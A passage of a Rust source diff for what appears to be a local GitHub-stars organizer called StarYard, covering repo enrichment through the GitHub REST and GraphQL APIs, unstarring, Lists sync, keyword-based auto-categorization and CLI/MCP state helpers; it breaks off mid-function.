+            let Some(r) = data.get(format!("r{i}")).filter(|v| !v.is_null()) else {
+                continue;
+            };
+            let topics: Vec<String> = r
+                .pointer("/repositoryTopics/nodes")
+                .and_then(|v| v.as_array())
+                .map(|a| a.iter()
+                    .filter_map(|n| n.pointer("/topic/name").and_then(|t| t.as_str()).map(String::from))
+                    .collect())
+                .unwrap_or_default();
+            // Normalize into the REST shape to_repo already understands.
+            let rest = json!({
+                "id": r.get("databaseId").cloned().unwrap_or(json!(0)),
+                "full_name": r.get("nameWithOwner").cloned().unwrap_or(json!("")),
+                "name": r.get("name").cloned().unwrap_or(json!("")),
+                "description": r.get("description").cloned().unwrap_or(json!("")),
+                "html_url": r.get("url").cloned().unwrap_or(json!("")),
+                "homepage": r.get("homepageUrl").cloned().unwrap_or(json!("")),
+                "stargazers_count": r.get("stargazerCount").cloned().unwrap_or(json!(0)),
+                "forks_count": r.get("forkCount").cloned().unwrap_or(json!(0)),
+                "archived": r.get("isArchived").cloned().unwrap_or(json!(false)),
+                "fork": r.get("isFork").cloned().unwrap_or(json!(false)),
+                "pushed_at": r.get("pushedAt").cloned().unwrap_or(json!("")),
+                "created_at": r.get("createdAt").cloned().unwrap_or(json!("")),
+                "language": r.pointer("/primaryLanguage/name").cloned().unwrap_or(json!("")),
+                "license": {"spdx_id": r.pointer("/licenseInfo/spdxId").cloned().unwrap_or(json!(""))},
+                "owner": {
+                    "login": r.pointer("/owner/login").cloned().unwrap_or(json!("")),
+                    "avatar_url": r.pointer("/owner/avatarUrl").cloned().unwrap_or(json!("")),
+                },
+                "topics": topics,
+            });
+            out.push(to_repo(&rest, None));
+        }
+    }
+    Some(out)
+}
+
+/// POST /api/releases {"repos": ["owner/repo", ...]} — latest release per repo.
+fn releases(body: &str, token: Option<&str>) -> Result<Value, (u16, String)> {
+    let parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "Send JSON like {\"repos\": [\"owner/repo\", ...]}".to_string()))?;
+    let names: Vec<String> = parsed
+        .get("repos")
+        .and_then(|v| v.as_array())
+        .map(|a| a.iter()
+            .filter_map(|v| v.as_str().and_then(parse_repo_ref))
+            .take(80)
+            .collect())
+        .unwrap_or_default();
+    let mut out: Vec<Value> = Vec::new();
+    for chunk in names.chunks(8) {
+        let results: Vec<Value> = std::thread::scope(|scope| {
+            let handles: Vec<_> = chunk.iter().map(|name| {
+                scope.spawn(move || {
+                    let url = format!("https://api.github.com/repos/{name}/releases/latest");
+                    match github_get(&url, token, false) {
+                        Ok(v) => json!({
+                            "repo": name,
+                            "tag": v.get("tag_name").and_then(|t| t.as_str()).unwrap_or(""),
+                            "name": v.get("name").and_then(|t| t.as_str()).unwrap_or(""),
+                            "published_at": v.get("published_at").and_then(|t| t.as_str()).unwrap_or(""),
+                            "url": v.get("html_url").and_then(|t| t.as_str()).unwrap_or(""),
+                        }),
+                        Err(_) => json!({"repo": name, "tag": "", "published_at": ""}),
+                    }
+                })
+            }).collect();
+            handles.into_iter().filter_map(|h| h.join().ok()).collect()
+        });
+        out.extend(results);
+    }
+    Ok(json!({"releases": out}))
+}
+
+fn graphql(token: &str, query: &str, variables: Value) -> Result<Value, String> {
+    let agent = agent();
+    let mut resp = agent
+        .post("https://api.github.com/graphql")
+        .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+        .header("Authorization", &format!("Bearer {}", token.trim()))
+        .send_json(json!({"query": query, "variables": variables}))
+        .map_err(|e| format!("Could not reach api.github.com: {e}"))?;
+    let code = resp.status().as_u16();
+    let body: Value = resp.body_mut().read_json()
+        .map_err(|_| "GitHub sent something unreadable.".to_string())?;
+    if code != 200 {
+        return Err(format!("GitHub API error {code}."));
+    }
+    if let Some(errors) = body.get("errors").and_then(|e| e.as_array()) {
+        if !errors.is_empty() {
+            let msg = errors[0].get("message").and_then(|m| m.as_str())
+                .unwrap_or("GraphQL error");
+            return Err(msg.to_string());
+        }
+    }
+    Ok(body.get("data").cloned().unwrap_or(json!({})))
+}
+
+/// POST /api/unstar {"repos": ["owner/repo", ...]} — needs a token with
+/// star-write access (classic PAT `user` scope or OAuth).
+fn unstar(body: &str, token: Option<&str>) -> Result<Value, (u16, String)> {
+    let token = token.ok_or((401,
+        "Unstarring needs a GitHub token with star-write access (classic PAT with `user` scope, or Connect GitHub).".to_string()))?;
+    let parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "Send JSON like {\"repos\": [\"owner/repo\"]}".to_string()))?;
+    let names: Vec<String> = parsed.get("repos").and_then(|v| v.as_array())
+        .map(|a| a.iter().filter_map(|v| v.as_str().and_then(parse_repo_ref)).take(200).collect())
+        .unwrap_or_default();
+    if names.is_empty() {
+        return Err((400, "No valid repos given.".into()));
+    }
+    let mut done = 0usize;
+    let mut errors: Vec<Value> = Vec::new();
+    for chunk in names.chunks(8) {
+        let results: Vec<Result<(), Value>> = std::thread::scope(|scope| {
+            let handles: Vec<_> = chunk.iter().map(|name| {
+                scope.spawn(move || {
+                    let agent = agent();
+                    let url = format!("https://api.github.com/user/starred/{name}");
+                    match agent.delete(&url)
+                        .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+                        .header("Authorization", &format!("Bearer {}", token.trim()))
+                        .header("Accept", "application/vnd.github+json")
+                        .call()
+                    {
+                        Ok(resp) if resp.status().as_u16() == 204 => Ok(()),
+                        Ok(resp) => Err(json!({"input": name,
+                            "error": format!("GitHub API error {}. Token may lack star-write scope.", resp.status().as_u16())})),
+                        Err(e) => Err(json!({"input": name, "error": e.to_string()})),
+                    }
+                })
+            }).collect();
+            handles.into_iter().map(|h| h.join().unwrap_or_else(|_| Err(json!({"input":"?","error":"crashed"})))).collect()
+        });
+        for r in results {
+            match r { Ok(()) => done += 1, Err(e) => errors.push(e) }
+        }
+    }
+    Ok(json!({"unstarred": done, "errors": errors}))
+}
+
+/// POST /api/lists-sync {"items": [{"repo": "owner/repo", "category": "AI & ML"}]}
+/// Mirrors StarYard categories into native GitHub Lists. NOTE:
+/// updateUserListsForItem replaces an item's entire list membership, so a
+/// synced repo ends up in exactly its StarYard category list. Needs a token
+/// with `user` scope. Lists cap at 32 per user on GitHub's side.
+fn lists_sync(body: &str, token: Option<&str>) -> Result<Value, (u16, String)> {
+    let token = token.ok_or((401,
+        "GitHub Lists sync needs a token with `user` scope (classic PAT) or Connect GitHub.".to_string()))?;
+    let parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "Send JSON like {\"items\": [{\"repo\": \"owner/repo\", \"category\": \"AI & ML\"}]}".to_string()))?;
+    let items: Vec<(String, String)> = parsed.get("items").and_then(|v| v.as_array())
+        .map(|a| a.iter().filter_map(|it| {
+            let repo = it.get("repo").and_then(|v| v.as_str()).and_then(parse_repo_ref)?;
+            let cat = it.get("category").and_then(|v| v.as_str())?.to_string();
+            Some((repo, cat))
+        }).take(1000).collect())
+        .unwrap_or_default();
+    if items.is_empty() {
+        return Err((400, "Nothing to sync.".into()));
+    }
+
+    // Existing lists.
+    let data = graphql(token,
+        "query { viewer { lists(first: 100) { nodes { id name } } } }", json!({}))
+        .map_err(|e| (502, e))?;
+    let mut list_ids: HashMap<String, String> = HashMap::new();
+    if let Some(nodes) = data.pointer("/viewer/lists/nodes").and_then(|v| v.as_array()) {
+        for n in nodes {
+            if let (Some(id), Some(name)) = (
+                n.get("id").and_then(|v| v.as_str()),
+                n.get("name").and_then(|v| v.as_str()),
+            ) {
+                list_ids.insert(name.to_lowercase(), id.to_string());
+            }
+        }
+    }
+    // Create missing category lists.
+    let mut created: Vec<String> = Vec::new();
+    let cats: Vec<String> = {
+        let mut seen = HashSet::new();
+        items.iter().map(|(_, c)| c.clone()).filter(|c| seen.insert(c.clone())).collect()
+    };
+    for cat in &cats {
+        if list_ids.contains_key(&cat.to_lowercase()) { continue; }
+        let data = graphql(token,
+            "mutation($name: String!) { createUserList(input: {name: $name, description: \"Organized by StarYard\", isPrivate: false}) { list { id } } }",
+            json!({"name": cat})).map_err(|e| (502, format!("Creating list {cat}: {e}")))?;
+        let id = data.pointer("/createUserList/list/id").and_then(|v| v.as_str())
+            .ok_or((502, format!("Creating list {cat}: no id returned")))?;
+        list_ids.insert(cat.to_lowercase(), id.to_string());
+        created.push(cat.clone());
+    }
+
+    // Repo node IDs in batches, then aliased membership mutations.
+    let mut synced = 0usize;
+    let mut errors: Vec<Value> = Vec::new();
+    for chunk in items.chunks(20) {
+        let mut query = String::from("query {");
+        for (i, (repo, _)) in chunk.iter().enumerate() {
+            let (owner, name) = repo.split_once('/').unwrap();
+            query.push_str(&format!(" r{i}: repository(owner: {owner:?}, name: {name:?}) {{ id }}"));
+        }
+        query.push('}');
+        let data = match graphql(token, &query, json!({})) {
+            Ok(d) => d,
+            Err(e) => { errors.push(json!({"error": e})); continue; }
+        };
+        let mut mutation = String::from("mutation {");
+        let mut count = 0usize;
+        for (i, (repo, cat)) in chunk.iter().enumerate() {
+            let Some(node_id) = data.pointer(&format!("/r{i}/id")).and_then(|v| v.as_str()) else {
+                errors.push(json!({"input": repo, "error": "repo not found"}));
+                continue;
+            };
+            let list_id = &list_ids[&cat.to_lowercase()];
+            mutation.push_str(&format!(
+                " m{i}: updateUserListsForItem(input: {{itemId: {node_id:?}, listIds: [{list_id:?}]}}) {{ clientMutationId }}"));
+            count += 1;
+        }
+        mutation.push('}');
+        if count == 0 { continue; }
+        match graphql(token, &mutation, json!({})) {
+            Ok(_) => synced += count,
+            Err(e) => errors.push(json!({"error": e})),
+        }
+        std::thread::sleep(Duration::from_millis(300));
+    }
+    Ok(json!({"synced": synced, "created_lists": created, "errors": errors}))
+}
+
+/// POST /api/enrich {"repos": ["owner/repo", "https://github.com/owner/repo", ...]}
+fn enrich(body: &str, token: Option<&str>, cache: &Cache) -> Result<Value, (u16, String)> {
+    let parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "Send JSON like {\"repos\": [\"owner/repo\", ...]}".to_string()))?;
+    let raw: Vec<String> = parsed
+        .get("repos")
+        .and_then(|v| v.as_array())
+        .map(|a| a.iter().filter_map(|v| v.as_str().map(String::from)).collect())
+        .unwrap_or_default();
+
+    if raw.len() > 2000 {
+        return Err((400, format!("That's {} entries — paste at most 2,000 lines at a time.", raw.len())));
+    }
+    let mut names: Vec<String> = Vec::new();
+    let mut seen: HashSet<String> = HashSet::new();
+    let mut errors: Vec<Value> = Vec::new();
+    for entry in &raw {
+        match parse_repo_ref(entry) {
+            Some(n) => {
+                if seen.insert(n.to_lowercase()) {
+                    names.push(n);
+                }
+            }
+            None => {
+                if !entry.trim().is_empty() && errors.len() < 50 {
+                    errors.push(json!({"input": entry, "error": "Not a recognizable owner/repo or GitHub URL"}));
+                }
+            }
+        }
+    }
+    if names.is_empty() {
+        return Err((400, "No valid repos in that list. Use one owner/repo (or GitHub URL) per line.".into()));
+    }
+    if names.len() > MAX_LIST_REPOS {
+        return Err((400, format!("That's {} repos — the list limit is {MAX_LIST_REPOS} at a time.", names.len())));
+    }
+
+    // With a token, GraphQL fetches ~50 repos per request. Fall through to
+    // REST on any failure or partial result.
+    if let Some(t) = token {
+        if names.len() > 8 {
+            if let Some(repos) = enrich_graphql(&names, t) {
+                if repos.len() >= names.len() * 9 / 10 {
+                    let found: HashSet<String> = repos.iter()
+                        .map(|r| r.full_name.to_lowercase()).collect();
+                    for n in &names {
+                        if !found.contains(&n.to_lowercase()) && errors.len() < 50 {
+                            errors.push(json!({"input": n, "error": "Not found on GitHub"}));
+                        }
+                    }
+                    return Ok(json!({
+                        "source": format!("pasted list ({} repos)", repos.len()),
+                        "count": repos.len(),
+                        "repos": repos,
+                        "errors": errors,
+                    }));
+                }
+            }
+        }
+    }
+
+    // Fetch in parallel batches; cache each repo for an hour. Stop early on
+    // rate limits (hammering on triggers secondary limits) and cap total time.
+    let mut repos: Vec<Repo> = Vec::new();
+    let started = Instant::now();
+    let mut stopped: Option<String> = None;
+    for chunk in names.chunks(8) {
+        if started.elapsed() > Duration::from_secs(120) {
+            stopped = Some("Stopped after 2 minutes — showing what finished. Run it again for the rest (finished repos are cached).".into());
+            break;
+        }
+        let results: Vec<Result<Repo, (u16, Value)>> = std::thread::scope(|scope| {
+            let handles: Vec<_> = chunk
+                .iter()
+                .map(|name| {
+                    scope.spawn(move || {
+                        let key = etag_key(&format!("repo:{}", name.to_lowercase()), token);
+                        if let Some(v) = cached(cache, &key) {
+                            return Ok(to_repo(&v, None));
+                        }
+                        let url = format!("https://api.github.com/repos/{name}");
+                        match github_get(&url, token, false) {
+                            Ok(v) => {
+                                store(cache, key, v.clone());
+                                Ok(to_repo(&v, None))
+                            }
+                            Err((code, msg)) => Err((code, json!({"input": name, "error": msg}))),
+                        }
+                    })
+                })
+                .collect();
+            handles.into_iter().map(|h| h.join().unwrap_or_else(|_| Err((500, json!({"input": "?", "error": "fetch crashed"}))))).collect()
+        });
+        let mut rate_limited = false;
+        for r in results {
+            match r {
+                Ok(repo) => repos.push(repo),
+                Err((code, e)) => {
+                    if code == 403 || code == 429 {
+                        rate_limited = true;
+                    }
+                    if errors.len() < 50 {
+                        errors.push(e);
+                    }
+                }
+            }
+        }
+        if rate_limited {
+            stopped = Some("GitHub rate limit hit mid-list — showing what finished. Add a token or wait for the reset, then run it again (finished repos are cached).".into());
+            break;
+        }
+    }
+    if let Some(msg) = stopped {
+        errors.push(json!({"input": "—", "error": msg}));
+    }
+
+    Ok(json!({
+        "source": "your list",
+        "count": repos.len(),
+        "repos": repos,
+        "errors": errors,
+    }))
+}
+
+/// Accepts "owner/repo", "github.com/owner/repo", full URLs, .git suffixes,
+/// and URLs with extra path (/tree/main, /releases, ...).
+fn parse_repo_ref(input: &str) -> Option<String> {
+    let mut s = input.trim().trim_matches(|c| c == '<' || c == '>' || c == '"' || c == '\'');
+    for prefix in ["https://", "http://", "git@github.com:", "ssh://git@github.com/"] {
+        if let Some(rest) = s.strip_prefix(prefix) {
+            s = rest;
+            break;
+        }
+    }
+    if let Some(rest) = s.strip_prefix("www.") {
+        s = rest;
+    }
+    if let Some(rest) = s.strip_prefix("github.com/") {
+        s = rest;
+    }
+    let s = s.split(['?', '#']).next().unwrap_or(s);
+    let parts: Vec<&str> = s.trim_matches('/').split('/').collect();
+    if parts.len() < 2 {
+        return None;
+    }
+    let owner = parts[0];
+    let repo = parts[1].strip_suffix(".git").unwrap_or(parts[1]);
+    // GitHub usernames can't contain dots — that also rejects stray
+    // non-GitHub URLs like example.com/foo.
+    let valid_owner = !owner.is_empty()
+        && owner.len() <= 39
+        && !owner.starts_with('-') && !owner.ends_with('-')
+        && owner.chars().all(|c| c.is_ascii_alphanumeric() || c == '-');
+    let valid_repo = !repo.is_empty()
+        && repo.len() <= 100
+        && !repo.starts_with('.')
+        && repo.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'));
+    if valid_owner && valid_repo {
+        Some(format!("{owner}/{repo}"))
+    } else {
+        None
+    }
+}
+
+fn to_repo(v: &Value, starred_at: Option<String>) -> Repo {
+    let s = |k: &str| v.get(k).and_then(|x| x.as_str()).unwrap_or("").to_string();
+    let n = |k: &str| v.get(k).and_then(|x| x.as_u64()).unwrap_or(0);
+    let topics: Vec<String> = v
+        .get("topics")
+        .and_then(|t| t.as_array())
+        .map(|a| a.iter().filter_map(|t| t.as_str().map(String::from)).collect())
+        .unwrap_or_default();
+    let owner = v
+        .get("owner")
+        .and_then(|o| o.get("login"))
+        .and_then(|l| l.as_str())
+        .unwrap_or("")
+        .to_string();
+    let avatar = v
+        .get("owner")
+        .and_then(|o| o.get("avatar_url"))
+        .and_then(|l| l.as_str())
+        .unwrap_or("")
+        .to_string();
+    let license = v
+        .get("license")
+        .and_then(|l| l.get("spdx_id"))
+        .and_then(|l| l.as_str())
+        .filter(|l| *l != "NOASSERTION")
+        .unwrap_or("")
+        .to_string();
+
+    let safe_url = |u: String| {
+        if u.starts_with("https://") || u.starts_with("http://") { u } else { String::new() }
+    };
+    let mut repo = Repo {
+        id: n("id"),
+        full_name: s("full_name"),
+        name: s("name"),
+        owner,
+        avatar_url: safe_url(avatar),
+        description: s("description"),
+        html_url: safe_url(s("html_url")),
+        homepage: safe_url(s("homepage")),
+        stars: n("stargazers_count"),
+        forks: n("forks_count"),
+        open_issues: n("open_issues_count"),
+        language: s("language"),
+        topics,
+        license,
+        updated_at: s("updated_at"),
+        pushed_at: s("pushed_at"),
+        created_at: s("created_at"),
+        starred_at,
+        archived: v.get("archived").and_then(|x| x.as_bool()).unwrap_or(false),
+        fork: v.get("fork").and_then(|x| x.as_bool()).unwrap_or(false),
+        category: String::new(),
+    };
+    repo.category = categorize(&repo).to_string();
+    repo
+}
+
+// ---------- Auto-categorization ----------
+// Scored keyword matching: topics count triple, the repo name double,
+// the description once. Highest score wins; ties break by rule order.
+
+const RULES: &[(&str, &[&str])] = &[
+    ("Emulation", &[
+        "emulator", "emulation", "emulate", "retroarch", "libretro", "pcsx",
+        "rpcs3", "yuzu", "ryujinx", "cemu", "mame", "arcade", "gameboy", "game-boy",
+        "nintendo", "playstation", "sega", "xbox", "nes", "snes", "flash player",
+        "retro gaming", "rom", "gamecube", "wii", "switch emulator", "ps2", "ps3",
+        "dreamcast", "dosbox", "scummvm", "dolphin-emu",
+    ]),
+    ("AI & ML", &[
+        "ai", "llm", "llms", "machine-learning", "machine learning", "deep-learning",
+        "deep learning", "neural", "gpt", "transformer", "diffusion", "chatbot",
+        "artificial-intelligence", "artificial intelligence", "nlp", "computer-vision",
+        "computer vision", "speech-recognition", "speech recognition", "text-to-speech",
+        "whisper", "ollama", "inference", "embedding", "embeddings", "rag",
+        "ai-agent", "ai agents", "agents", "agent framework", "generative-ai",
+        "stable-diffusion", "pytorch", "tensorflow", "fine-tuning", "local llm",
+        "run llms", "ocr", "image generation", "voice cloning", "transcription",
+        "openai", "chatgpt", "claude", "huggingface", "speech-to-text",
+        "text-to-image", "multimodal", "gguf", "llama", "semantic-search", "copilot",
+        "large language model", "large language models",
+    ]),
+    ("Security", &[
+        "security", "pentest", "penetration testing", "vulnerability", "exploit",
+        "password", "password-manager", "password manager", "encryption", "vpn",
+        "firewall", "osint", "hacking", "malware", "reverse-engineering",
+        "reverse engineering", "fuzzing", "authentication", "2fa", "totp",
+        "privacy", "ad-block", "adblock", "ad-blocking", "tracker blocking",
+        "oauth", "sso", "crypto", "cryptography", "secrets", "dns", "wireguard",
+        "authenticator",
+    ]),
+    ("Games", &[
+        "game", "games", "gaming", "gamedev", "game-engine", "game engine",
+        "game-development", "minecraft", "steam", "godot", "unity", "unity3d",
+        "unreal", "unreal-engine", "roguelike", "rpg", "multiplayer",
+        "game server", "modding", "mods", "pygame", "raylib", "shader",
+    ]),
+    ("Media & Design", &[
+        "video", "audio", "music", "photo", "photos", "image editor", "image-editor",
+        "design", "streaming", "media server", "media-server", "ffmpeg", "drawing",
+        "painting", "3d", "cad", "animation", "video editor", "podcast", "ebook",
+        "reader", "wallpaper", "icon", "font", "screenshot", "recording",
+        "downloader", "youtube", "jellyfin", "plex", "audiobook", "music-player",
+        "video-player", "transcoding", "pdf", "photo-management", "image",
+    ]),
+    ("Data & Databases", &[
+        "database", "sql", "postgres", "postgresql", "sqlite", "mysql", "redis",
+        "mongodb", "vector database", "vector-db", "analytics", "etl",
+        "spreadsheet", "dataframe", "search engine", "elasticsearch", "key-value",
+        "orm", "kafka", "data-pipeline", "time-series", "duckdb", "clickhouse",
+        "full-text-search",
+    ]),
+    ("Mobile", &[
+        "android", "ios", "mobile", "react-native", "flutter", "iphone", "ipad",
+        "termux", "fdroid", "f-droid",
+    ]),
+    ("Automation", &[
+        "automation", "workflow", "home-automation", "home automation", "scraper",
+        "scraping", "web-scraping", "cron", "bot", "n8n", "smart home", "iot",
+        "home assistant", "homeassistant", "mqtt", "zigbee", "webhooks",
+        "scheduler", "ansible", "terraform",
+    ]),
+    ("Productivity", &[
+        "note-taking", "notes", "todo", "task-manager", "task manager", "calendar",
+        "email client", "wiki", "knowledge-base", "knowledge base", "office",
+        "note taking", "personal knowledge",
+    ]),
+    ("Web & Frontend", &[
+        "web", "frontend", "front-end", "react", "vue", "svelte", "angular", "css",
+        "browser", "website", "web framework", "web-framework", "http server",
+        "static site", "landing page", "ui components", "component library",
+        "tailwind", "javascript framework", "nextjs", "astro", "cms", "wordpress",
+        "browser-extension", "wasm", "pwa", "design-system",
+    ]),
+    ("System & OS", &[
+        "linux", "kernel", "operating-system", "operating system", "window manager",
+        "desktop environment", "shell", "filesystem", "file manager", "file-manager",
+        "homelab", "docker", "kubernetes", "monitoring", "backup", "system monitor",
+        "dotfiles", "terminal emulator", "virtual machine", "virtualization",
+        "hypervisor", "bootloader", "distro", "package manager", "window-manager",
+        "compositor", "wayland", "sync", "synchronization", "file-sharing",
+        "file sharing", "networking", "proxy", "reverse-proxy", "container",
+        "containers", "observability", "metrics", "remote-desktop", "selfhosted",
+        "cloud storage", "file transfer",
+    ]),
+    ("Dev Tools", &[
+        "cli", "command-line", "command line", "terminal", "editor", "ide", "git",
+        "compiler", "linter", "formatter", "debugger", "devtools", "developer tools",
+        "sdk", "api client", "code editor", "text editor", "programming",
+        "build tool", "testing", "documentation", "vim", "neovim", "lsp",
+        "language-server", "language server", "tui", "static-analysis",
+    ]),
+];
+
+// Platform topics describe where it runs, not what it's for — worth less.
+const PLATFORM_TOPICS: &[&str] = &["android", "ios", "linux", "windows", "macos", "flutter"];
+
+fn categorize(repo: &Repo) -> &'static str {
+    let norm = |t: &str| t.to_lowercase().replace(['-', '_'], " ");
+    let name = format!(" {} ", norm(&repo.name));
+    let desc = format!(" {} ", norm(&repo.description));
+    let topics: Vec<String> = repo.topics.iter().map(|t| norm(t)).collect();
+
+    let mut best: (&'static str, i32) = ("Other", 1); // score floor: need >= 2
+    for (category, keywords) in RULES {
+        let mut topic_score = 0i32;
+        let mut score = 0i32;
+        for kw in *keywords {
+            let kw = norm(kw);
+            // Exact topic match, tolerant of hyphens and plurals ("photos" ~ "photo").
+            if topics.iter().any(|t| *t == kw || *t == format!("{kw}s") || format!("{t}s") == kw) {
+                topic_score += if PLATFORM_TOPICS.contains(&kw.as_str()) { 1 } else { 3 };
+            }
+            // Name: whole word (or plural), or a bounded phrase — never a raw
+            // substring ("unity" must not match "community").
+            let name_hit = if kw.contains(' ') {
+                name.contains(&format!(" {kw} "))
+            } else {
+                name.split_whitespace().any(|w| w == kw || w == format!("{kw}s"))
+            };
+            if name_hit {
+                score += 2;
+            }
+            // Description: short keywords need boundaries; "terminal emulator"
+            // is a System thing, not Emulation.
+            if kw == "emulator" && desc.contains("terminal emulator") {
+                continue;
+            }
+            if kw.len() <= 3 {
+                let hit = [" ", ",", ".", ":", ";", ")", "!"].iter()
+                    .any(|end| desc.contains(&format!(" {kw}{end}")))
+                    || desc.contains(&format!("({kw} "));
+                if hit {
+                    score += 1;
+                }
+            } else if desc.contains(&kw) {
+                score += 1;
+            }
+        }
+        score += topic_score.min(6); // cap topic stacking
+        if score > best.1 {
+            best = (category, score);
+        }
+    }
+    best.0
+}
+
+// ---------- HTTP helpers ----------
+
+fn header_value(req: &tiny_http::Request, name: &str) -> Option<String> {
+    req.headers()
+        .iter()
+        .find(|h| h.field.as_str().as_str().eq_ignore_ascii_case(name))
+        .map(|h| h.value.as_str().to_string())
+}
+
+fn query_param(query: &str, key: &str) -> Option<String> {
+    query.split('&').find_map(|pair| {
+        let (k, v) = pair.split_once('=')?;
+        if k == key {
+            Some(url_decode(v))
+        } else {
+            None
+        }
+    })
+}
+
+fn url_decode(s: &str) -> String {
+    let bytes = s.replace('+', " ").into_bytes();
+    let mut out = Vec::with_capacity(bytes.len());
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i] == b'%' && i + 2 < bytes.len() {
+            if let Ok(n) = u8::from_str_radix(std::str::from_utf8(&bytes[i + 1..i + 3]).unwrap_or(""), 16) {
+                out.push(n);
+                i += 3;
+                continue;
+            }
+        }
+        out.push(bytes[i]);
+        i += 1;
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+fn html_response(body: &str) -> Response<std::io::Cursor<Vec<u8>>> {
+    Response::from_string(body)
+        .with_header(Header::from_bytes(&b"Content-Type"[..], &b"text/html; charset=utf-8"[..]).unwrap())
+        .with_header(Header::from_bytes(&b"Cache-Control"[..], &b"no-store"[..]).unwrap())
+        .with_header(Header::from_bytes(&b"X-Content-Type-Options"[..], &b"nosniff"[..]).unwrap())
+        .with_header(Header::from_bytes(&b"Content-Security-Policy"[..],
+            &b"default-src 'self'; img-src https: data:; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline'; connect-src 'self'"[..]).unwrap())
+}
+
+fn json_response(value: Value) -> Response<std::io::Cursor<Vec<u8>>> {
+    Response::from_string(value.to_string())
+        .with_header(Header::from_bytes(&b"Content-Type"[..], &b"application/json; charset=utf-8"[..]).unwrap())
+        .with_header(Header::from_bytes(&b"Cache-Control"[..], &b"no-store"[..]).unwrap())
+        .with_header(Header::from_bytes(&b"X-Content-Type-Options"[..], &b"nosniff"[..]).unwrap())
+}
+
+// ---------- CLI + MCP agent access ----------
+// Reads ~/.staryard/state.json directly; no server needed. MCP is JSON-RPC
+// 2.0 over stdio (initialize / tools/list / tools/call), hand-rolled to keep
+// the dependency list tiny.
+
+fn load_state() -> Value {
+    std::fs::read_to_string(state_path())
+        .ok()
+        .and_then(|t| serde_json::from_str(&t).ok())
+        .unwrap_or_else(|| json!({"repos": [], "personal": {}, "overrides": {}}))
+}
+
+fn state_repos(state: &Value) -> Vec<Value> {
+    state.get("repos").and_then(|v| v.as_array()).cloned().unwrap_or_default()
+}
+
+fn personal_for(state: &Value, repo: &Value) -> Value {
+    let personal = state.get("personal").cloned().unwrap_or(json!({}));
+    let id = repo.get("id").and_then(|v| v.as_u64()).unwrap_or(0);
+    if id > 0 {
+        if let Some(p) = personal.get(id.to_string()) {
+            return p.clone();
+        }
+    }
+    let full = repo.get("full_name").and_then(|v| v.as_str()).unwrap_or("");
+    personal.get(full).cloned().unwrap_or(json!({}))
+}
+
+fn category_for(state: &Value, repo: &Value) -> String {
+    let overrides = state.get("overrides").cloned().unwrap_or(json!({}));
+    let id = repo.get("id").and_then(|v| v.as_u64()).unwrap_or(0);
+    if id > 0 {
+        if let Some(c) = overrides.get(id.to_string()).and_then(|v| v.as_str()) {
+            return c.to_string();
+        }
+    }
+    let full = repo.get("full_name").and_then(|v| v.as_str()).unwrap_or("");
+    if let Some(c) = overrides.get(full).and_then(|v| v.as_str()) {
+        return c.to_string();
+    }
+    repo.get("category").and_then(|v| v.as_str()).unwrap_or("Other").to_string()
+}
+
+fn health_of(repo: &Value) -> &'static str {
+    if repo.get("archived").and_then(|v| v.as_bool()).unwrap_or(false) {
+        return "archived";
+    }
+    let pushed = repo.get("pushed_at").and_then(|v| v.as_str()).unwrap_or("");
+    // YYYY-MM-DD prefix compare against rough cutoffs from system time.
+    let now_days = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| (d.as_secs() / 86400) as i64)
+        .unwrap_or(0);
+    let days = parse_date_days(pushed);
+    match days {
+        Some(d) if now_days - d <= 90 => "active",
+        Some(d) if now_days - d <= 365 => "quiet",
+        Some(_) => "stale",
+        None => "unknown",
+    }
+}
+
+fn parse_date_days(s: &str) -> Option<i64> {
+    let (y, rest) = s.split_once('-')?;
+    let (m, rest) = rest.split_once('-')?;
+    let d: i64 = rest.get(..2)?.parse().ok()?;
+    let (y, m): (i64, i64) = (y.parse().ok()?, m.parse().ok()?);
+    // Days since epoch via civil calendar algorithm.
+    let y_adj = if m <= 2 { y - 1 } else { y };
+    let era = if y_adj >= 0 { y_adj } else { y_adj - 399 } / 400;
+    let yoe = y_adj - era * 400;
+    let mp = (m + 9) % 12;
+    let doy = (153 * mp + 2) / 5 + d - 1;
+    let doe = yoe * 365 + yoe / 4 - yoe / 100 + doy;
+    Some(era * 146097 + doe - 719468)
+}
+
+fn repo_matches(state: &Value, repo: &Value, query: &str) -> bool {
+    let pers = personal_for(state, repo);
+    let get = |k: &str| repo.get(k).and_then(|v| v.as_str()).unwrap_or("").to_lowercase();
+    let haystack = format!(
+        "{} {} {} {} {} {}",
+        get("full_name"), get("description"),
+        repo.get("topics").map(|t| t.to_string()).unwrap_or_default(),
+        category_for(state, repo), get("language"),
+        pers.get("note").and_then(|v| v.as_str()).unwrap_or("")
+    ).to_lowercase().replace(['-', '_'], " ");
+    query.to_lowercase().split_whitespace().all(|tok| {
+        if let Some((k, v)) = tok.split_once(':') {
+            match k {
+                "lang" => get("language") == v,
+                "cat" => category_for(state, repo).to_lowercase().contains(&v.replace(['-', '_'], " ")),
+                "topic" => repo.get("topics").and_then(|t| t.as_array())
+                    .map(|a| a.iter().any(|t| t.as_str() == Some(v))).unwrap_or(false),
+                "status" => pers.get("status").and_then(|s| s.as_str()) == Some(v),
+                "tag" => pers.get("tags").and_then(|t| t.as_array())
+                    .map(|a| a.iter().any(|t| t.as_str().map(|s| s.to_lowercase()) == Some(v.to_string())))
+                    .unwrap_or(false),
+                "health" => health_of(repo) == v,
+                "is" => v == "archived" && repo.get("archived").and_then(|b| b.as_bool()).unwrap_or(false),
+                "has" => match v {
+                    "note" => pers.get("note").and_then(|n| n.as_str()).map(|n| !n.is_empty()).unwrap_or(false),
+                    "status" => pers.get("status").and_then(|n| n.as_str()).map(|n| !n.is_empty()).unwrap_or(false),
+                    _ => true,
+                },
+                "no" => match v {
+                    "status" => pers.get("status").and_then(|n| n.as_str()).map(|n| n.is_empty()).unwrap_or(true),
+                    _ => true,
+                },
+                "stars" => {
+                    let n = repo.get("stars").and_then(|s| s.as_u64()).unwrap_or(0);
